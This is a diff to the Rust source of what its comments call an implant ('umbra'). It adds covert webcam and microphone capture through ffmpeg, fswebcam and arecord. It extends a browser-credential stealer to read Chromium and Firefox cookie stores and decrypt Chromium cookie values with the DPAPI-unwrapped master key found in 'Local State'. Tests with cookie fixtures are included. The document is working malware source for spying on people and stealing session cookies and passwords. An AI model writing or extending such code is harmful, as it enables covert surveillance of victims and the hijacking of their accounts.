@@ -548,6 +548,248 @@ fn capture_screen() -> Result<Vec<u8>, String> {
 }
 
 // ---------------------------------------------------------------------------
+// The camera and the microphone
+// ---------------------------------------------------------------------------
+//
+// Neither device has a driver in the implant: a frame of the camera
+// or a few seconds of the microphone is the work of the capture tools
+// of the system (ffmpeg and its platform friends), the same way the
+// screen of Linux is the work of xwd.  A machine without the tools
+// answers with the list of what was tried, never with invented media.
+
+/// The most media one capture may carry.
+const MAX_MEDIA_BYTES: usize = 32 * 1024 * 1024;
+
+/// One frame of the camera, as JPEG bytes.
+///
+/// `device` names the capture device when the operator knows it
+/// (`/dev/video1` on Linux, an avfoundation index on macOS, a DirectShow
+/// name on Windows); without one the platform default is asked for.
+pub fn camera_frame(device: Option<&str>) -> Result<Vec<u8>, String> {
+    let mut tried: Vec<String> = Vec::new();
+    let (format, input) = camera_input(device);
+    let ffmpeg: [&str; 16] = [
+        "ffmpeg",
+        "-hide_banner",
+        "-loglevel",
+        "error",
+        "-y",
+        "-f",
+        format.as_str(),
+        "-i",
+        input.as_str(),
+        "-frames:v",
+        "1",
+        "-f",
+        "image2pipe",
+        "-vcodec",
+        "mjpeg",
+        "-",
+    ];
+    tried.push("ffmpeg".to_string());
+    if let Some(data) = run_tool(ffmpeg[0], &ffmpeg[1..], 30) {
+        if data.len() > 128 {
+            return media_checked(data);
+        }
+    }
+    #[cfg(target_os = "linux")]
+    {
+        // fswebcam writes a file; the pipe-shaped tools above speak
+        // stdout, a file is the shape this one speaks.
+        let path =
+            std::env::temp_dir().join(format!("umbra-camera-{}.jpg", std::process::id()));
+        let target = path.to_string_lossy().to_string();
+        let args = ["-r", "640x480", "--no-banner", "-d", input.as_str(), &target];
+        tried.push("fswebcam".to_string());
+        if run_tool("fswebcam", &args, 30).is_some() {
+            if let Ok(data) = std::fs::read(&path) {
+                let _ = std::fs::remove_file(&path);
+                if data.len() > 128 {
+                    return media_checked(data);
+                }
+            }
+        }
+        let _ = std::fs::remove_file(&path);
+    }
+    Err(format!(
+        "the camera could not be read: none of {} answered (no capture device, or no capture tool installed)",
+        tried.join(", ")
+    ))
+}
+
+/// A few seconds of the microphone, as WAV bytes.
+///
+/// The length is the operator's (`seconds`, clamped to two minutes);
+/// the device is the platform default unless `device` names one.
+pub fn microphone(seconds: u64, device: Option<&str>) -> Result<Vec<u8>, String> {
+    let secs = seconds.clamp(1, 120);
+    let secs_text = secs.to_string();
+    let mut tried: Vec<String> = Vec::new();
+    let (format, input) = microphone_input(device);
+    let ffmpeg: [&str; 14] = [
+        "ffmpeg",
+        "-hide_banner",
+        "-loglevel",
+        "error",
+        "-y",
+        "-f",
+        format.as_str(),
+        "-i",
+        input.as_str(),
+        "-t",
+        secs_text.as_str(),
+        "-f",
+        "wav",
+        "-",
+    ];
+    tried.push("ffmpeg".to_string());
+    if let Some(data) = run_tool(ffmpeg[0], &ffmpeg[1..], secs + 15) {
+        if data.len() > 128 {
+            return media_checked(data);
+        }
+    }
+    #[cfg(target_os = "linux")]
+    {
+        // arecord is the other voice of ALSA: with no file named it
+        // writes the WAV to its stdout.
+        let args = ["-d", secs_text.as_str()];
+        tried.push("arecord".to_string());
+        if let Some(data) = run_tool("arecord", &args, secs + 15) {
+            if data.len() > 128 {
+                return media_checked(data);
+            }
+        }
+    }
+    Err(format!(
+        "the microphone could not be read: none of {} answered (no capture device, or no capture tool installed)",
+        tried.join(", ")
+    ))
+}
+
+/// The capture format and input of the camera, ffmpeg-shaped.
+#[cfg(target_os = "macos")]
+fn camera_input(device: Option<&str>) -> (String, String) {
+    ("avfoundation".to_string(), device.unwrap_or("0").to_string())
+}
+
+/// The capture format and input of the camera, ffmpeg-shaped.
+#[cfg(windows)]
+fn camera_input(device: Option<&str>) -> (String, String) {
+    (
+        "dshow".to_string(),
+        format!("video={}", device.unwrap_or("Integrated Camera")),
+    )
+}
+
+/// The capture format and input of the camera, ffmpeg-shaped.
+#[cfg(not(any(windows, target_os = "macos")))]
+fn camera_input(device: Option<&str>) -> (String, String) {
+    (
+        "video4linux2".to_string(),
+        device.unwrap_or("/dev/video0").to_string(),
+    )
+}
+
+/// The capture format and input of the microphone, ffmpeg-shaped.
+#[cfg(target_os = "macos")]
+fn microphone_input(device: Option<&str>) -> (String, String) {
+    (
+        "avfoundation".to_string(),
+        format!(":{}", device.unwrap_or("0")),
+    )
+}
+
+/// The capture format and input of the microphone, ffmpeg-shaped.
+#[cfg(windows)]
+fn microphone_input(device: Option<&str>) -> (String, String) {
+    (
+        "dshow".to_string(),
+        format!("audio={}", device.unwrap_or("Microphone")),
+    )
+}
+
+/// The capture format and input of the microphone, ffmpeg-shaped.
+#[cfg(not(any(windows, target_os = "macos")))]
+fn microphone_input(device: Option<&str>) -> (String, String) {
+    ("alsa".to_string(), device.unwrap_or("default").to_string())
+}
+
+/// The size law of the media captures: a frame, or a few seconds of
+/// sound, fits; a runaway tool does not get to fill the result.
+fn media_checked(data: Vec<u8>) -> Result<Vec<u8>, String> {
+    if data.len() > MAX_MEDIA_BYTES {
+        return Err(format!(
+            "the capture is {} bytes, over the {} the implant will carry",
+            data.len(),
+            MAX_MEDIA_BYTES
+        ));
+    }
+    Ok(data)
+}
+
+/// Run one capture tool with an output pipe and a deadline.
+///
+/// The deadline matters: a camera that never answers must not hold
+/// the cycle hostage, so the child is killed when its time is up and
+/// the caller hears about the tools that were tried, not a hang.  The
+/// pipe is drained by a thread of its own, so a chatty tool cannot
+/// fill its pipe and stop moving while the deadline is watched.
+fn run_tool(program: &str, args: &[&str], timeout_secs: u64) -> Option<Vec<u8>> {
+    use std::io::Read;
+    use std::process::{Command, Stdio};
+    use std::sync::mpsc;
+    let mut child = Command::new(program)
+        .args(args)
+        .stdin(Stdio::null())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::null())
+        .spawn()
+        .ok()?;
+    let mut pipe = child.stdout.take()?;
+    let (sender, receiver) = mpsc::channel::<Vec<u8>>();
+    std::thread::spawn(move || {
+        let mut buf = Vec::new();
+        let mut chunk = [0u8; 8192];
+        loop {
+            match pipe.read(&mut chunk) {
+                Ok(0) => break,
+                Ok(n) => {
+                    buf.extend_from_slice(&chunk[..n]);
+                    if buf.len() > MAX_MEDIA_BYTES * 2 {
+                        break;
+                    }
+                }
+                Err(_) => break,
+            }
+        }
+        let _ = sender.send(buf);
+    });
+    let deadline = std::time::Instant::now() + Duration::from_secs(timeout_secs.max(1));
+    loop {
+        match child.try_wait() {
+            Ok(Some(status)) => {
+                // The reader ends at EOF, which the exit causes, and
+                // its buffer is the whole capture.
+                let out = receiver.recv().unwrap_or_default();
+                if status.success() && !out.is_empty() {
+                    return Some(out);
+                }
+                return None;
+            }
+            Ok(None) => {
+                if std::time::Instant::now() >= deadline {
+                    let _ = child.kill();
+                    let _ = child.wait();
+                    return None;
+                }
+                std::thread::sleep(Duration::from_millis(25));
+            }
+            Err(_) => return None,
+        }
+    }
+}
+
+// ---------------------------------------------------------------------------
 // The wireless networks
 // ---------------------------------------------------------------------------
 
@@ -709,27 +951,59 @@ fn wlan_profile_names(text: &str) -> Vec<String> {
 /// The report is the shape of the credential report of the framework:
 /// the accounts and the services are named, and the material itself is
 /// only there when the operator asks for it.
-pub fn browser_creds() -> Result<(String, Vec<Credential>), String> {
+pub fn browser_creds(
+    want_passwords: bool,
+    want_cookies: bool,
+) -> Result<(String, Vec<Credential>), String> {
+    let label = if want_cookies && !want_passwords {
+        "browser.cookies"
+    } else {
+        "browser.creds"
+    };
     let mut found: Vec<Credential> = Vec::new();
     let mut notes: Vec<String> = Vec::new();
-    for (browser, path) in browser_files() {
-        if !path.exists() {
-            continue;
+    if want_passwords {
+        for (browser, path) in browser_files() {
+            if !path.exists() {
+                continue;
+            }
+            notes.push(format!("{}: {}", browser, path.display()));
+            match chrome_login_data(&path, &browser) {
+                Ok(mut entries) => found.append(&mut entries),
+                Err(e) => notes.push(format!("{}: {}", browser, e)),
+            }
         }
-        notes.push(format!("{}: {}", browser, path.display()));
-        match chrome_login_data(&path, &browser) {
-            Ok(mut entries) => found.append(&mut entries),
-            Err(e) => notes.push(format!("{}: {}", browser, e)),
+        for (browser, path) in firefox_logins() {
+            if !path.exists() {
+                continue;
+            }
+            notes.push(format!("{}: {}", browser, path.display()));
+            match firefox_entries(&path, &browser) {
+                Ok(mut entries) => found.append(&mut entries),
+                Err(e) => notes.push(format!("{}: {}", browser, e)),
+            }
         }
     }
-    for (browser, path) in firefox_logins() {
-        if !path.exists() {
-            continue;
+    if want_cookies {
+        for (browser, path) in browser_cookie_files() {
+            if !path.exists() {
+                continue;
+            }
+            notes.push(format!("{}: {}", browser, path.display()));
+            match chrome_cookies(&path, &browser) {
+                Ok(mut entries) => found.append(&mut entries),
+                Err(e) => notes.push(format!("{}: {}", browser, e)),
+            }
         }
-        notes.push(format!("{}: {}", browser, path.display()));
-        match firefox_entries(&path, &browser) {
-            Ok(mut entries) => found.append(&mut entries),
-            Err(e) => notes.push(format!("{}: {}", browser, e)),
+        for (browser, path) in firefox_cookie_files() {
+            if !path.exists() {
+                continue;
+            }
+            notes.push(format!("{}: {}", browser, path.display()));
+            match firefox_cookies(&path, &browser) {
+                Ok(mut entries) => found.append(&mut entries),
+                Err(e) => notes.push(format!("{}: {}", browser, e)),
+            }
         }
     }
     if found.is_empty() && notes.is_empty() {
@@ -740,7 +1014,8 @@ pub fn browser_creds() -> Result<(String, Vec<Credential>), String> {
     }
     let mut out = String::new();
     out.push_str(&format!(
-        "browser.creds: {} pieces of material in {} profiles\n",
+        "{}: {} pieces of material in {} profiles\n",
+        label,
         found.len(),
         notes.len()
     ));
@@ -751,22 +1026,25 @@ pub fn browser_creds() -> Result<(String, Vec<Credential>), String> {
         ));
     }
     for note in &notes {
-        out.push_str(&format!("browser.creds: {}\n", note));
+        out.push_str(&format!("{}: {}\n", label, note));
     }
     if found.is_empty() {
-        out.push_str(
-            "browser.creds: the material itself is not readable: the databases of the browsers are locked to the user that wrote them\n",
-        );
+        out.push_str(&format!(
+            "{}: the material itself is not readable: the databases of the browsers are locked to the user that wrote them\n",
+            label
+        ));
     }
     Ok((out, found))
 }
 
 /// The login databases of the Chromium browsers.
-fn browser_files() -> Vec<(String, PathBuf)> {
+/// The profile directories of the Chromium browsers: the name of the
+/// browser and the directory of one profile (Default, Profile 1, ...)
+/// under its root.  The login database lives in the directory, the
+/// cookie store beside it or under `Network\`.
+fn chromium_profile_dirs() -> Vec<(String, PathBuf)> {
     let mut out: Vec<(String, PathBuf)> = Vec::new();
-    // The profile roots of the Chromium browsers, once per platform:
-    // every profile directory under a root (Default, Profile 1, ...) with
-    // a Login Data database is one.
+    // The profile roots of the Chromium browsers, once per platform.
     let roots: Vec<(&str, PathBuf)> = if cfg!(target_os = "windows") {
         let local = std::env::var("LOCALAPPDATA")
             .map(PathBuf::from)
@@ -815,19 +1093,42 @@ fn browser_files() -> Vec<(String, PathBuf)> {
                 .collect();
             profiles.sort();
             for profile in profiles {
-                let login = profile.join("Login Data");
-                if login.exists() {
-                    out.push((name.to_string(), login));
-                }
+                out.push((name.to_string(), profile));
             }
         }
     }
     out
 }
 
-/// The login databases of Firefox.
-fn firefox_logins() -> Vec<(String, PathBuf)> {
+/// The login databases of the Chromium browsers.
+fn browser_files() -> Vec<(String, PathBuf)> {
     let mut out: Vec<(String, PathBuf)> = Vec::new();
+    for (name, profile) in chromium_profile_dirs() {
+        let login = profile.join("Login Data");
+        if login.exists() {
+            out.push((name, login));
+        }
+    }
+    out
+}
+
+/// The cookie stores of the Chromium browsers: `Cookies` beside the
+/// login database, and `Network\Cookies` in the profiles that moved it
+/// there (every Chromium since the eighty-first version or so).
+fn browser_cookie_files() -> Vec<(String, PathBuf)> {
+    let mut out: Vec<(String, PathBuf)> = Vec::new();
+    for (name, profile) in chromium_profile_dirs() {
+        for candidate in [profile.join("Cookies"), profile.join("Network").join("Cookies")] {
+            if candidate.exists() {
+                out.push((name.clone(), candidate));
+            }
+        }
+    }
+    out
+}
+
+/// The profile directories of Firefox.
+fn firefox_profiles() -> Vec<PathBuf> {
     let base = if cfg!(target_os = "windows") {
         std::env::var("APPDATA")
             .map(PathBuf::from)
@@ -838,12 +1139,35 @@ fn firefox_logins() -> Vec<(String, PathBuf)> {
         home().join(".mozilla")
     };
     let profiles = base.join("Firefox").join("Profiles");
+    let mut out = Vec::new();
     if let Ok(dirs) = std::fs::read_dir(&profiles) {
         for entry in dirs.flatten() {
-            let path = entry.path().join("logins.json");
-            if path.exists() {
-                out.push(("firefox".to_string(), path));
-            }
+            out.push(entry.path());
+        }
+    }
+    out
+}
+
+/// The login files of Firefox.
+fn firefox_logins() -> Vec<(String, PathBuf)> {
+    let mut out: Vec<(String, PathBuf)> = Vec::new();
+    for profile in firefox_profiles() {
+        let path = profile.join("logins.json");
+        if path.exists() {
+            out.push(("firefox".to_string(), path));
+        }
+    }
+    out
+}
+
+/// The cookie stores of Firefox: `cookies.sqlite` in the profile, the
+/// values in the clear.
+fn firefox_cookie_files() -> Vec<(String, PathBuf)> {
+    let mut out: Vec<(String, PathBuf)> = Vec::new();
+    for profile in firefox_profiles() {
+        let path = profile.join("cookies.sqlite");
+        if path.exists() {
+            out.push(("firefox".to_string(), path));
         }
     }
     out
@@ -1247,6 +1571,12 @@ fn column_index(columns: &[String], name: &str) -> Result<usize, String> {
         .ok_or_else(|| format!("the logins table has no {name} column"))
 }
 
+/// The index of a column that may not be there: the old cookie stores
+/// held the value in the clear and had no encrypted column at all.
+fn column_index_opt(columns: &[String], name: &str) -> Option<usize> {
+    columns.iter().position(|c| c == name)
+}
+
 fn record_text(record: &[Value], index: usize) -> String {
     match record.get(index) {
         Some(Value::Text(s)) => s.clone(),
@@ -1270,25 +1600,152 @@ fn record_int(record: &[Value], index: usize) -> i64 {
     }
 }
 
+/// The cookies of a Chromium cookie store.
+///
+/// The store is the sibling of the login database and keeps the same
+/// shape: the host and the name in the clear, the value a `v10` blob
+/// under the same master key as the passwords, or — in a store old
+/// enough — plain text in the `value` column.  A cookie whose blob the
+/// master key did not open is still reported, with the confidence its
+/// opacity earns.
+fn chrome_cookies(path: &PathBuf, browser: &str) -> Result<Vec<Credential>, String> {
+    let master = chrome_master_key(path);
+    chrome_cookies_with_master(path, browser, master.as_deref())
+}
+
+/// The cookie scan with the master key named: the tests open the
+/// fixture with a key they chose, because DPAPI does not run here.
+fn chrome_cookies_with_master(
+    path: &PathBuf,
+    browser: &str,
+    master: Option<&[u8]>,
+) -> Result<Vec<Credential>, String> {
+    let data = std::fs::read(path).map_err(|e| format!("the database could not be read: {e}"))?;
+    let db = SqliteDb::open(&data)?;
+    let (root, columns) = db.table("cookies")?;
+    let host_at = column_index(&columns, "host_key")?;
+    let name_at = column_index(&columns, "name")?;
+    let enc_at = column_index_opt(&columns, "encrypted_value");
+    let plain_at = column_index_opt(&columns, "value");
+    let mut out = Vec::new();
+    for record in db.rows(root)? {
+        let host = record_text(&record, host_at);
+        let name = record_text(&record, name_at);
+        if host.is_empty() && name.is_empty() {
+            continue;
+        }
+        let blob = enc_at
+            .map(|at| record_blob(&record, at))
+            .unwrap_or_default();
+        let plain = plain_at
+            .map(|at| record_text(&record, at))
+            .unwrap_or_default();
+        let mut entry = Credential::new("cookie", browser)
+            .with_target(&host)
+            .with_account(&name);
+        if !blob.is_empty() {
+            entry = match chrome_password(master, &blob) {
+                Some(value) => entry
+                    .with_confidence(95)
+                    .with_note("the cookie of the browser, decrypted")
+                    .with_bytes(&value),
+                None => entry
+                    .with_confidence(40)
+                    .with_note("the cookie is stored encrypted and the master key did not open it"),
+            };
+        } else if !plain.is_empty() {
+            entry = entry
+                .with_confidence(90)
+                .with_note("the cookie of the browser, in the clear")
+                .with_bytes(plain.as_bytes());
+        }
+        out.push(entry);
+    }
+    if out.is_empty() {
+        return Err("the store holds no cookie of this user".to_string());
+    }
+    Ok(out)
+}
+
+/// The cookies of a Firefox profile.
+///
+/// `cookies.sqlite` keeps the values in the clear — the host and the
+/// name beside the value, no blob to open: the one browser whose
+/// sessions the implant can simply read.
+fn firefox_cookies(path: &PathBuf, browser: &str) -> Result<Vec<Credential>, String> {
+    let data = std::fs::read(path).map_err(|e| format!("the database could not be read: {e}"))?;
+    let db = SqliteDb::open(&data)?;
+    let (root, columns) = db.table("moz_cookies")?;
+    let host_at = column_index(&columns, "host")?;
+    let name_at = column_index(&columns, "name")?;
+    let value_at = column_index(&columns, "value")?;
+    let mut out = Vec::new();
+    for record in db.rows(root)? {
+        let host = record_text(&record, host_at);
+        let name = record_text(&record, name_at);
+        let value = record_text(&record, value_at);
+        if host.is_empty() && name.is_empty() {
+            continue;
+        }
+        let mut entry = Credential::new("cookie", browser)
+            .with_target(&host)
+            .with_account(&name)
+            .with_confidence(90)
+            .with_note("the cookie of the browser, in the clear");
+        if !value.is_empty() {
+            entry = entry.with_bytes(value.as_bytes());
+        }
+        out.push(entry);
+    }
+    if out.is_empty() {
+        return Err("the store holds no cookie of this user".to_string());
+    }
+    Ok(out)
+}
+
 /// The Chromium master key of a profile.  The "Local State" file of the
 /// browser root holds os_crypt.encrypted_key: base64 of the word "DPAPI"
 /// plus a DPAPI blob that unwraps to the 32-byte AES key.  None off
 /// Windows, and None when there is nothing to read.
 fn chrome_master_key(login_data: &PathBuf) -> Option<Vec<u8>> {
-    let profile = login_data.parent()?;
-    let root = profile.parent()?;
-    for dir in [root, profile] {
-        let raw = std::fs::read_to_string(dir.join("Local State")).ok()?;
-        let encoded = json_string_field(&raw, "encrypted_key")?;
-        let blob = crate::ws::base64_decode(&encoded)?;
-        let blob = blob.strip_prefix(b"DPAPI")?;
-        if let Some(key) = open_dpapi(blob) {
-            if key.len() == 32 {
+    // The file sits a few directories above the database — the cookies
+    // of a modern Chrome live under `Network\`, the key above them —
+    // so the search climbs until it finds one or runs out of parents.
+    let mut dir = login_data.parent()?;
+    for _ in 0..5 {
+        if let Some(state) = find_local_state(dir) {
+            if let Some(key) = local_state_key(&state) {
                 return Some(key);
             }
         }
+        dir = dir.parent()?;
     }
     None
+}
+
+/// The `Local State` file of a directory, when the directory has one.
+fn find_local_state(dir: &Path) -> Option<PathBuf> {
+    let path = dir.join("Local State");
+    if path.exists() {
+        Some(path)
+    } else {
+        None
+    }
+}
+
+/// The master key of a `Local State` file: the DPAPI blob of its
+/// `encrypted_key` field, unwrapped.  Thirty-two bytes or nothing.
+fn local_state_key(path: &Path) -> Option<Vec<u8>> {
+    let raw = std::fs::read_to_string(path).ok()?;
+    let encoded = json_string_field(&raw, "encrypted_key")?;
+    let blob = crate::ws::base64_decode(&encoded)?;
+    let blob = blob.strip_prefix(b"DPAPI")?;
+    let key = open_dpapi(blob)?;
+    if key.len() == 32 {
+        Some(key)
+    } else {
+        None
+    }
 }
 
 /// One string field of a JSON text, found by its key.  Enough for the one
@@ -2156,5 +2613,101 @@ mod tests {
             "RFBBUEk="
         );
         assert!(json_string_field(text, "missing").is_none());
+    }
+
+    #[test]
+    fn chromium_cookies_open_with_the_master_key() {
+        // The fixture: a real cookie store with one v10 cookie under
+        // the key [7; 32], one in the clear, and one under another key.
+        let dir = std::env::temp_dir().join(format!("umbra-ck-test-{}", std::process::id()));
+        std::fs::create_dir_all(&dir).unwrap();
+        let path = dir.join("Cookies");
+        std::fs::write(&path, include_bytes!("fixtures/chromium_cookies.sqlite")).unwrap();
+        let entries = chrome_cookies_with_master(&path, "chrome", Some(&[7u8; 32])).unwrap();
+        let _ = std::fs::remove_dir_all(&dir);
+        assert_eq!(entries.len(), 3);
+        let session = entries
+            .iter()
+            .find(|e| e.account == "sessionid")
+            .expect("the session cookie is reported");
+        assert_eq!(session.kind, "cookie");
+        assert_eq!(session.target, ".example.com");
+        assert_eq!(session.confidence, 95);
+        assert_eq!(session.secret, "super-session-cookie-value");
+        let legacy = entries
+            .iter()
+            .find(|e| e.account == "oldpref")
+            .expect("the legacy cookie is reported");
+        assert_eq!(legacy.confidence, 90);
+        assert_eq!(legacy.secret, "plaintext-legacy-value");
+        let csrf = entries
+            .iter()
+            .find(|e| e.account == "csrf")
+            .expect("the sealed cookie is still named");
+        assert_eq!(csrf.confidence, 40);
+        assert!(csrf.secret.is_empty());
+    }
+
+    #[test]
+    fn chromium_cookies_without_the_key_stay_sealed_honestly() {
+        let dir = std::env::temp_dir().join(format!("umbra-ck-test-{}", std::process::id()));
+        std::fs::create_dir_all(&dir).unwrap();
+        let path = dir.join("Cookies");
+        std::fs::write(&path, include_bytes!("fixtures/chromium_cookies.sqlite")).unwrap();
+        let entries = chrome_cookies_with_master(&path, "chrome", None).unwrap();
+        let _ = std::fs::remove_dir_all(&dir);
+        let session = entries
+            .iter()
+            .find(|e| e.account == "sessionid")
+            .expect("the sealed cookie is still named");
+        assert_eq!(session.confidence, 40);
+        assert!(session.secret.is_empty());
+        let legacy = entries
+            .iter()
+            .find(|e| e.account == "oldpref")
+            .expect("the clear cookie needs no key");
+        assert_eq!(legacy.secret, "plaintext-legacy-value");
+    }
+
+    #[test]
+    fn firefox_cookies_are_in_the_clear() {
+        let dir = std::env::temp_dir().join(format!("umbra-ffck-test-{}", std::process::id()));
+        std::fs::create_dir_all(&dir).unwrap();
+        let path = dir.join("cookies.sqlite");
+        std::fs::write(&path, include_bytes!("fixtures/firefox_cookies.sqlite")).unwrap();
+        let entries = firefox_cookies(&path, "firefox").unwrap();
+        let _ = std::fs::remove_dir_all(&dir);
+        assert_eq!(entries.len(), 2);
+        let session = entries
+            .iter()
+            .find(|e| e.account == "sessionid")
+            .expect("the session cookie is reported");
+        assert_eq!(session.kind, "cookie");
+        assert_eq!(session.target, "example.com");
+        assert_eq!(session.confidence, 90);
+        assert_eq!(session.secret, "ff-session-value");
+    }
+
+    #[test]
+    fn local_state_is_found_where_the_browser_keeps_it() {
+        let dir = std::env::temp_dir().join(format!("umbra-ls-test-{}", std::process::id()));
+        let nested = dir.join("Default").join("Network");
+        std::fs::create_dir_all(&nested).unwrap();
+        assert!(find_local_state(&nested).is_none());
+        let state = dir.join("Local State");
+        std::fs::write(&state, "{}").unwrap();
+        assert_eq!(find_local_state(&dir), Some(state));
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn run_tool_captures_output_and_honours_the_deadline() {
+        let out = run_tool("printf", &["hello"], 5).expect("printf answers");
+        assert_eq!(out, b"hello".to_vec());
+        let started = std::time::Instant::now();
+        assert!(run_tool("sleep", &["30"], 1).is_none());
+        assert!(started.elapsed() < Duration::from_secs(10));
+        assert!(run_tool("umbra-no-such-tool", &[], 2).is_none());
     }
 }
